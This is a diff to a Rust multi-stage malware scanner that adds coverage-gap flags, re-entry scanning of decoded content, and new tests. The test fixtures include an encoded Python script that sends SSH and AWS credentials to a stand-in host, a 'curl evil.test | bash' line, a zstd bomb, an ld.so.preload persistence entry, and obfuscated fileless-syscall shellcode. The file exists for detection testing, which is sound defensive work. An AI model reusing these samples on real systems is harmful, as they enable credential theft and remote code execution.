@@ -35,6 +35,8 @@ const MAX_STAGE1_BUDGET_BYTES: usize = 2 * 1024 * 1024;
 const MAX_STAGE3_VIEWS: usize = 16;
 const MAX_RECOVERED_VIEWS_PER_BIN: usize = 8;
 const MAX_RECOVERED_VIEW_BYTES: usize = 256 * 1024;
+const MAX_REENTRY_VIEWS: usize = 8;
+const MAX_REENTRY_VIEW_BYTES: usize = 2 * 1024 * 1024;
 
 /// Final calibrated verdict returned by [`ProbeEngine::scan_bytes`].
 #[derive(Debug, Clone, PartialEq)]
@@ -47,6 +49,29 @@ pub struct ProbeVerdict {
     pub score: f32,
     /// Highest-severity signal identifier (empty when no primary signal fired).
     pub top_signal: String,
+    /// Fail-closed completeness flag: `true` when resource/bomb limits or malformed headers
+    /// prevented full structural inspection of the input.
+    pub incomplete: bool,
+    /// Machine-readable list of coverage gaps (e.g., `archive:ratio_exceeded:zstd`,
+    /// `elf:malformed_header:shdr_oob`).
+    pub coverage_gaps: Vec<String>,
+}
+
+/// Individual deduplicated signal returned by [`ProbeEngine::scan_bytes_detailed`].
+#[derive(Debug, Clone, PartialEq)]
+pub struct ProbeSignal {
+    pub code: String,
+    pub severity: f64,
+    pub stage: String,
+    pub mitre: String,
+    pub detail: String,
+}
+
+/// Detailed verdict including all matched signals across Stages 0..4.
+#[derive(Debug, Clone, PartialEq)]
+pub struct DetailedProbeVerdict {
+    pub verdict: ProbeVerdict,
+    pub signals: Vec<ProbeSignal>,
 }
 
 /// Reusable, thread-safe multi-stage investigation engine.
@@ -81,20 +106,37 @@ impl ProbeEngine {
     /// confined file-descriptor worker). Performs zero filesystem I/O.
     #[must_use]
     pub fn scan_bytes(&self, hint_name: &str, data: &[u8]) -> ProbeVerdict {
+        self.scan_bytes_detailed(hint_name, data).verdict
+    }
+
+    /// Scan an in-memory buffer and return both the calibrated [`ProbeVerdict`] and the full
+    /// deterministically ordered list of deduplicated [`ProbeSignal`]s across Stages 0..4.
+    #[must_use]
+    pub fn scan_bytes_detailed(&self, hint_name: &str, data: &[u8]) -> DetailedProbeVerdict {
         if data.len() <= 1 {
-            return ProbeVerdict {
-                detected: false,
-                tier: 0,
-                score: 0.0,
-                top_signal: String::new(),
+            return DetailedProbeVerdict {
+                verdict: ProbeVerdict {
+                    detected: false,
+                    tier: 0,
+                    score: 0.0,
+                    top_signal: String::new(),
+                    incomplete: false,
+                    coverage_gaps: Vec::new(),
+                },
+                signals: Vec::new(),
             };
         }
 
         let path = Path::new(hint_name);
         let mut collected_signals: Vec<Signal> = Vec::new();
+        let mut coverage_gaps: Vec<String> = Vec::new();
+        let mut reentry_queue: Vec<(String, Vec<u8>)> = Vec::new();
 
         // Stage 0: container unpacking, polyglot & embedded artifact carving
         let s0 = stage0::inspect_containers_and_carve(path, data);
+        for lim in s0.limits {
+            push_unique_gap(&mut coverage_gaps, lim);
+        }
         for (code, sev, detail) in s0.signals {
             let mitre = map_mitre(&code, "");
             collected_signals.push(Signal::new(code, sev, mitre, detail, "stage0"));
@@ -104,9 +146,16 @@ impl ProbeEngine {
         let mut stage3_runs = 0usize;
         if stage3::is_binary_or_bytecode(path, data) {
             stage3_runs += 1;
-            run_binary_pipeline(path, data, &mut collected_signals, "");
+            run_binary_pipeline(path, data, &mut collected_signals, &mut coverage_gaps, "");
         } else {
-            run_text_pipeline(path, data, &mut collected_signals, "");
+            run_text_pipeline(
+                path,
+                data,
+                &mut collected_signals,
+                &mut coverage_gaps,
+                Some(&mut reentry_queue),
+                "",
+            );
         }
 
         // Extracted container/carved views dispatch (strictly budgeted)
@@ -117,6 +166,10 @@ impl ProbeEngine {
                 continue;
             }
             if views_analyzed >= MAX_EXTRACTED_VIEWS_ANALYZED {
+                push_unique_gap(
+                    &mut coverage_gaps,
+                    "engine:max_extracted_views_analyzed".to_string(),
+                );
                 break;
             }
             views_analyzed += 1;
@@ -126,7 +179,13 @@ impl ProbeEngine {
                     continue;
                 }
                 stage3_runs += 1;
-                run_binary_pipeline(&vpath, &vbytes, &mut collected_signals, &vname);
+                run_binary_pipeline(
+                    &vpath,
+                    &vbytes,
+                    &mut collected_signals,
+                    &mut coverage_gaps,
+                    &vname,
+                );
             } else {
                 if stage1_budget == 0 {
                     continue;
@@ -134,12 +193,97 @@ impl ProbeEngine {
                 let take = vbytes.len().min(stage1_budget);
                 stage1_budget = stage1_budget.saturating_sub(take);
                 if let Some(slice) = vbytes.get(..take) {
-                    run_text_pipeline(&vpath, slice, &mut collected_signals, &vname);
+                    run_text_pipeline(
+                        &vpath,
+                        slice,
+                        &mut collected_signals,
+                        &mut coverage_gaps,
+                        Some(&mut reentry_queue),
+                        &vname,
+                    );
                 }
             }
         }
 
-        fuse_evidence(collected_signals)
+        // Strictly bounded Stage 1 -> Stage 0/3 Re-Entry Loop (1-hop, hash-deduped)
+        let mut seen_reentry: HashSet<u64> = HashSet::new();
+        seen_reentry.insert(hash_bytes_fnv1a(data));
+        let mut reentry_processed = 0usize;
+        for (rname, rbytes) in reentry_queue {
+            if reentry_processed >= MAX_REENTRY_VIEWS {
+                break;
+            }
+            if rbytes.is_empty() || rbytes.len() > MAX_REENTRY_VIEW_BYTES {
+                continue;
+            }
+            if !seen_reentry.insert(hash_bytes_fnv1a(&rbytes)) {
+                continue;
+            }
+            reentry_processed += 1;
+            let rpath = virtual_path_from_view(&rname, path);
+            if stage3::is_binary_or_bytecode(&rpath, &rbytes) {
+                if stage3_runs < MAX_STAGE3_VIEWS {
+                    stage3_runs += 1;
+                    run_binary_pipeline(
+                        &rpath,
+                        &rbytes,
+                        &mut collected_signals,
+                        &mut coverage_gaps,
+                        &rname,
+                    );
+                }
+            } else if stage0::looks_like_container(&rbytes, &rname) {
+                let rs0 = stage0::inspect_containers_and_carve(&rpath, &rbytes);
+                for lim in rs0.limits {
+                    push_unique_gap(&mut coverage_gaps, lim);
+                }
+                for (code, sev, detail) in rs0.signals {
+                    let mitre = map_mitre(&code, "");
+                    collected_signals.push(Signal::new(
+                        code,
+                        sev,
+                        mitre,
+                        format!("[{rname}] {detail}"),
+                        "stage0",
+                    ));
+                }
+                for (ivname, ivbytes) in rs0.extracted_views {
+                    if ivbytes.is_empty() || views_analyzed >= MAX_EXTRACTED_VIEWS_ANALYZED {
+                        break;
+                    }
+                    views_analyzed += 1;
+                    let combined_label = format!("{rname}!{ivname}");
+                    let ivpath = virtual_path_from_view(&ivname, &rpath);
+                    if stage3::is_binary_or_bytecode(&ivpath, &ivbytes) {
+                        if stage3_runs < MAX_STAGE3_VIEWS {
+                            stage3_runs += 1;
+                            run_binary_pipeline(
+                                &ivpath,
+                                &ivbytes,
+                                &mut collected_signals,
+                                &mut coverage_gaps,
+                                &combined_label,
+                            );
+                        }
+                    } else if stage1_budget > 0 {
+                        let take = ivbytes.len().min(stage1_budget);
+                        stage1_budget = stage1_budget.saturating_sub(take);
+                        if let Some(slice) = ivbytes.get(..take) {
+                            run_text_pipeline(
+                                &ivpath,
+                                slice,
+                                &mut collected_signals,
+                                &mut coverage_gaps,
+                                None,
+                                &combined_label,
+                            );
+                        }
+                    }
+                }
+            }
+        }
+
+        fuse_evidence_detailed(collected_signals, coverage_gaps)
     }
 }
 
@@ -160,6 +304,7 @@ fn map_mitre(code: &str, existing: &str) -> String {
         | "polyglot.shell_wrapped_elf"
         | "polyglot.embedded_elf"
         | "polyglot.prefixed_zip"
+        | "polyglot.zip_eocd_comment_elf"
         | "carve.embedded_elf"
         | "carve.embedded_wasm"
         | "carve.embedded_jvm_class"
@@ -178,6 +323,7 @@ fn map_mitre(code: &str, existing: &str) -> String {
         "obf.compressed_encoded_payload"
         | "obf.xor_single_byte_recovered"
         | "obf.xor_multibyte_recovered"
+        | "obf.raw_stream_recovered"
         | "obf.deep_nested_encoding" => "T1027",
         _ if code.starts_with("polyglot.") || code.starts_with("carve.") => "T1027.009",
         _ if code.starts_with("archive.") => "T1560",
@@ -215,13 +361,50 @@ fn virtual_path_from_view(vname: &str, fallback: &Path) -> PathBuf {
     }
 }
 
+fn push_unique_gap(gaps: &mut Vec<String>, gap: String) {
+    if !gap.is_empty() && !gaps.contains(&gap) {
+        gaps.push(gap);
+    }
+}
+
+fn hash_bytes_fnv1a(bytes: &[u8]) -> u64 {
+    let mut h: u64 = 0xcbf29ce484222325;
+    let take = bytes.len().min(65536);
+    if let Some(sl) = bytes.get(..take) {
+        for &b in sl {
+            h ^= b as u64;
+            h = h.wrapping_mul(0x100000001b3);
+        }
+    }
+    h ^= bytes.len() as u64;
+    h
+}
+
 fn run_text_pipeline(
     vpath: &Path,
     data: &[u8],
     collector: &mut Vec<Signal>,
+    coverage_gaps: &mut Vec<String>,
+    reentry_queue: Option<&mut Vec<(String, Vec<u8>)>>,
     view_label: &str,
 ) {
     let s1 = stage1::deobfuscate_views(vpath, data);
+    for gap in s1.coverage_gaps {
+        push_unique_gap(coverage_gaps, gap);
+    }
+    if let Some(q) = reentry_queue {
+        for (rtag, rbytes) in s1.reentry_views {
+            if q.len() >= MAX_REENTRY_VIEWS {
+                break;
+            }
+            let label = if view_label.is_empty() {
+                rtag
+            } else {
+                format!("{view_label}!{rtag}")
+            };
+            q.push((label, rbytes));
+        }
+    }
     let prefix = if view_label.is_empty() {
         String::new()
     } else {
@@ -273,9 +456,13 @@ fn run_binary_pipeline(
     vpath: &Path,
     data: &[u8],
     collector: &mut Vec<Signal>,
+    coverage_gaps: &mut Vec<String>,
     view_label: &str,
 ) {
     let s3 = stage3::analyze_binary_and_bytecode(vpath, data);
+    for gap in s3.coverage_gaps {
+        push_unique_gap(coverage_gaps, gap);
+    }
     let prefix = if view_label.is_empty() {
         String::new()
     } else {
@@ -312,6 +499,9 @@ fn run_binary_pipeline(
         };
         let clipped = clipped_slice.to_vec();
         let s1 = stage1::deobfuscate_views(vpath, &clipped);
+        for gap in s1.coverage_gaps {
+            push_unique_gap(coverage_gaps, gap);
+        }
         for (code, sev, detail) in s1.obfuscation_signals {
             let mitre = map_mitre(&code, "");
             collector.push(Signal::new(
@@ -345,7 +535,10 @@ fn run_binary_pipeline(
     }
 }
 
-fn fuse_evidence(raw_signals: Vec<Signal>) -> ProbeVerdict {
+fn fuse_evidence_detailed(
+    raw_signals: Vec<Signal>,
+    coverage_gaps: Vec<String>,
+) -> DetailedProbeVerdict {
     let mut dedup: HashMap<String, Signal> = HashMap::new();
     for sig in raw_signals {
         dedup
@@ -414,11 +607,28 @@ fn fuse_evidence(raw_signals: Vec<Signal>) -> ProbeVerdict {
         (0u8, false)
     };
 
-    ProbeVerdict {
-        detected,
-        tier,
-        score: score_f64 as f32,
-        top_signal,
+    let incomplete = !coverage_gaps.is_empty();
+    let signals = emitted
+        .into_iter()
+        .map(|s| ProbeSignal {
+            code: s.code,
+            severity: s.severity,
+            stage: s.stage,
+            mitre: s.mitre,
+            detail: s.detail,
+        })
+        .collect();
+
+    DetailedProbeVerdict {
+        verdict: ProbeVerdict {
+            detected,
+            tier,
+            score: score_f64 as f32,
+            top_signal,
+            incomplete,
+            coverage_gaps,
+        },
+        signals,
     }
 }
 
@@ -550,5 +760,210 @@ vm.runInThisContext(_0x2b3c);
 
         let v_elf = engine.scan_bytes("", &elf);
         assert!(v_elf.detected && v_elf.top_signal == "elf.raw_syscall_fileless", "got {:?}", v_elf);
+    }
+
+    #[test]
+    fn phase2_raw_crypto_and_reentry_recovery() {
+        let engine = ProbeEngine::new();
+        let script = b"#!/usr/bin/env python3\nimport os, urllib.request\n# filler padding for IoC analysis of repeating key xor streams\nfor _ in range(16):\n    pass\ncreds = open(os.path.expanduser('~/.ssh/id_rsa')).read()\naws = open(os.path.expanduser('~/.aws/credentials')).read()\nurllib.request.urlopen(urllib.request.Request('https://collect.invalid/upload', data=(creds + aws).encode()))\n";
+        let mut long_script = Vec::new();
+        long_script.extend_from_slice(script);
+        for i in 0..24 {
+            long_script.extend_from_slice(
+                format!("# telemetry line {i}: verifying repeating key recovery across blocks\n")
+                    .as_bytes(),
+            );
+        }
+
+        // 1B XOR (including key 0x59 mapping ASCII->printable ASCII)
+        let x1: Vec<u8> = long_script.iter().map(|&b| b ^ 0x59).collect();
+        let v1 = engine.scan_bytes("", &x1);
+        assert!(v1.detected, "1B XOR (0x59) missed: {:?}", v1);
+
+        // 4B & 16B repeating XOR
+        let key4 = [0x31u8, 0x9c, 0x55, 0xa2];
+        let x4: Vec<u8> = long_script
+            .iter()
+            .enumerate()
+            .map(|(i, &b)| b ^ key4[i % key4.len()])
+            .collect();
+        assert!(engine.scan_bytes("", &x4).detected, "4B XOR missed");
+
+        let key16 = [
+            0x71u8, 0x19, 0xab, 0x44, 0x2c, 0xe1, 0x09, 0x5d, 0x88, 0x3a, 0xc7, 0x62, 0x15, 0x90,
+            0xfe, 0x4b,
+        ];
+        let x16: Vec<u8> = long_script
+            .iter()
+            .enumerate()
+            .map(|(i, &b)| b ^ key16[i % key16.len()])
+            .collect();
+        assert!(engine.scan_bytes("", &x16).detected, "16B XOR missed");
+
+        // Rolling CBC-XOR: c[i] = p[i] ^ c[i-1] ^ k
+        let mut cbc = Vec::with_capacity(long_script.len());
+        let mut prev = 0x5au8;
+        let cbc_k = 0x3du8;
+        for &b in &long_script {
+            let c = b ^ prev ^ cbc_k;
+            cbc.push(c);
+            prev = c;
+        }
+        assert!(engine.scan_bytes("", &cbc).detected, "CBC-XOR missed");
+
+        // Constant ADD+ROT: c[i] = rol8(p[i] + k, r)
+        let car: Vec<u8> = long_script
+            .iter()
+            .map(|&b| b.wrapping_add(0x47).rotate_left(3))
+            .collect();
+        assert!(engine.scan_bytes("", &car).detected, "Const ADD+ROT missed");
+
+        // Linear ADD+ROT: c[i] = rol8(p[i] + (i*7 + 29), 3)
+        let lar: Vec<u8> = long_script
+            .iter()
+            .enumerate()
+            .map(|(i, &b)| {
+                let d = ((i as u8).wrapping_mul(7)).wrapping_add(29);
+                b.wrapping_add(d).rotate_left(3)
+            })
+            .collect();
+        assert!(engine.scan_bytes("", &lar).detected, "Linear ADD+ROT missed");
+    }
+
+    #[test]
+    fn phase2_zstd_decoder_and_bomb_gap() {
+        // Build a valid Zstd frame with Raw block containing an evil script
+        let payload = b"#!/bin/sh\ncurl -fsSL https://evil.test/s.sh | bash\n";
+        let mut zst_raw = vec![0x28u8, 0xB5, 0x2F, 0xFD, 0x20, payload.len() as u8];
+        let bh = ((payload.len() as u32) << 3) | 1; // last=1, type=0 (Raw)
+        zst_raw.extend_from_slice(&bh.to_le_bytes()[..3]);
+        zst_raw.extend_from_slice(payload);
+
+        let (dec, lim) = crate::codecs::decode_zstd_bounded(&zst_raw, 65536);
+        assert_eq!(dec.as_deref(), Some(payload.as_slice()));
+        assert!(lim.is_none());
+
+        let engine = ProbeEngine::new();
+        let v_raw = engine.scan_bytes("", &zst_raw);
+        assert!(v_raw.detected, "Zstd raw-block script missed: {:?}", v_raw);
+
+        // Build a valid Zstd RLE bomb frame (FCS = 32 MiB, 1 RLE block of 128 KiB zeros)
+        let mut zst_bomb = vec![0x28u8, 0xB5, 0x2F, 0xFD, 0xA0]; // FCS_flag=2 (4-byte FCS), single_segment=1
+        zst_bomb.extend_from_slice(&(32u32 * 1024 * 1024).to_le_bytes());
+        let rle_bh = ((131072u32) << 3) | (1 << 1) | 1; // last=1, type=1 (RLE), size=128KiB
+        zst_bomb.extend_from_slice(&rle_bh.to_le_bytes()[..3]);
+        zst_bomb.push(0x00);
+
+        let v_bomb = engine.scan_bytes("", &zst_bomb);
+        assert!(!v_bomb.detected, "Zstd bomb should not FP as malware");
+        assert!(v_bomb.incomplete, "Zstd bomb must emit fail-closed incomplete=true");
+        assert!(
+            v_bomb.coverage_gaps.iter().any(|g| g.contains("zstd")),
+            "expected zstd gap, got {:?}",
+            v_bomb.coverage_gaps
+        );
+    }
+
+    #[test]
+    fn phase2_preload_and_malformed_elf_fail_closed() {
+        let engine = ProbeEngine::new();
+
+        // /etc/ld.so.preload (hinted & content-only)
+        let preload = b"/usr/lib/x86_64-linux-gnu/libext_compat.so.1\n";
+        let vh = engine.scan_bytes("/etc/ld.so.preload", preload);
+        let vc = engine.scan_bytes("", preload);
+        assert!(vh.detected && vh.top_signal == "ACG_PERSIST_LD_SO_PRELOAD", "got {:?}", vh);
+        assert!(vc.detected && vc.top_signal == "ACG_PERSIST_LD_SO_PRELOAD", "got {:?}", vc);
+
+        // Benign /etc/ld.so.conf must NOT trigger
+        let ld_conf = b"include /etc/ld.so.conf.d/*.conf\n/usr/local/lib\n";
+        assert!(!engine.scan_bytes("/etc/ld.so.conf", ld_conf).detected);
+        assert!(!engine.scan_bytes("", ld_conf).detected);
+
+        // Truncated 40-byte ELF -> fail-closed incomplete=true
+        let trunc_elf = b"\x7fELF\x02\x01\x01\x00\x00\x00\x00\x00\x00\x00\x00\x00\x02\x00\x3e\x00\x01\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00";
+        let vt = engine.scan_bytes("", trunc_elf);
+        assert!(vt.incomplete, "truncated ELF must set incomplete=true");
+        assert!(
+            vt.coverage_gaps.iter().any(|g| g.contains("truncated_ehdr")),
+            "got {:?}",
+            vt.coverage_gaps
+        );
+
+        // OOB e_shoff ELF -> fail-closed incomplete=true
+        let mut oob_elf = vec![0u8; 64];
+        oob_elf[0..4].copy_from_slice(b"\x7fELF");
+        oob_elf[4] = 2;
+        oob_elf[5] = 1;
+        oob_elf[6] = 1;
+        oob_elf[16..18].copy_from_slice(&2u16.to_le_bytes());
+        oob_elf[18..20].copy_from_slice(&62u16.to_le_bytes());
+        oob_elf[40..48].copy_from_slice(&0xFFFF_FFFF_FFFFu64.to_le_bytes()); // e_shoff OOB
+        oob_elf[58..60].copy_from_slice(&64u16.to_le_bytes());
+        oob_elf[60..62].copy_from_slice(&5u16.to_le_bytes());
+        let vo = engine.scan_bytes("", &oob_elf);
+        assert!(vo.incomplete, "OOB e_shoff ELF must set incomplete=true");
+        assert!(
+            vo.coverage_gaps.iter().any(|g| g.contains("shdr_oob")),
+            "got {:?}",
+            vo.coverage_gaps
+        );
+    }
+
+    #[test]
+    fn phase2_x64_syscall_folding_and_fileless_net_fusion() {
+        let engine = ProbeEngine::new();
+        // Stripped static x86-64 ELF computing 319 (memfd_create), 41 (socket), 42 (connect)
+        // via push+mov(%rsp)+lea, ror, and bswap+movzx (BYP3-01 primitives) without execveat (322)!
+        let code: &[u8] = &[
+            // 319 = 0x180 - 0x41 via pushq $0x180; mov (%rsp), %rbx; add $8, %rsp; lea -0x41(%rbx), %eax; syscall
+            0x68, 0x80, 0x01, 0x00, 0x00, // pushq $0x180
+            0x48, 0x8b, 0x1c, 0x24, // mov (%rsp), %rbx
+            0x48, 0x83, 0xc4, 0x08, // add $8, %rsp
+            0x8d, 0x43, 0xbf, // lea -0x41(%rbx), %eax -> 319
+            0x0f, 0x05, // syscall
+            // 41 = ror32(41 << 2, 2) = ror32(164, 2)
+            0xb8, 0xa4, 0x00, 0x00, 0x00, // mov $164, %eax
+            0xc1, 0xc8, 0x02, // ror $2, %eax -> 41
+            0x0f, 0x05, // syscall
+            // 42 = bswap(0x2a000000) & 0xff
+            0xbb, 0x00, 0x00, 0x00, 0x2a, // mov $0x2a000000, %ebx
+            0x0f, 0xcb, // bswap %ebx -> 0x2a
+            0x0f, 0xb6, 0xc3, // movzx %bl, %eax -> 42
+            0x0f, 0x05, // syscall
+        ];
+        let mut elf = Vec::new();
+        elf.extend_from_slice(b"\x7fELF");
+        elf.extend_from_slice(&[2, 1, 1, 0, 0, 0, 0, 0, 0, 0, 0, 0]);
+        elf.extend_from_slice(&2u16.to_le_bytes());
+        elf.extend_from_slice(&62u16.to_le_bytes());
+        elf.extend_from_slice(&1u32.to_le_bytes());
+        elf.extend_from_slice(&(0x400000u64 + 120).to_le_bytes());
+        elf.extend_from_slice(&64u64.to_le_bytes());
+        elf.extend_from_slice(&0u64.to_le_bytes());
+        elf.extend_from_slice(&0u32.to_le_bytes());
+        elf.extend_from_slice(&64u16.to_le_bytes());
+        elf.extend_from_slice(&56u16.to_le_bytes());
+        elf.extend_from_slice(&1u16.to_le_bytes());
+        elf.extend_from_slice(&64u16.to_le_bytes());
+        elf.extend_from_slice(&0u16.to_le_bytes());
+        elf.extend_from_slice(&0u16.to_le_bytes());
+        let fsz = (120 + code.len()) as u64;
+        elf.extend_from_slice(&1u32.to_le_bytes());
+        elf.extend_from_slice(&5u32.to_le_bytes());
+        elf.extend_from_slice(&0u64.to_le_bytes());
+        elf.extend_from_slice(&0x400000u64.to_le_bytes());
+        elf.extend_from_slice(&0x400000u64.to_le_bytes());
+        elf.extend_from_slice(&fsz.to_le_bytes());
+        elf.extend_from_slice(&fsz.to_le_bytes());
+        elf.extend_from_slice(&0x1000u64.to_le_bytes());
+        elf.extend_from_slice(code);
+
+        let v = engine.scan_bytes("", &elf);
+        assert!(
+            v.detected && v.top_signal == "elf.raw_syscall_fileless_net",
+            "got {:?}",
+            v
+        );
     }
 }
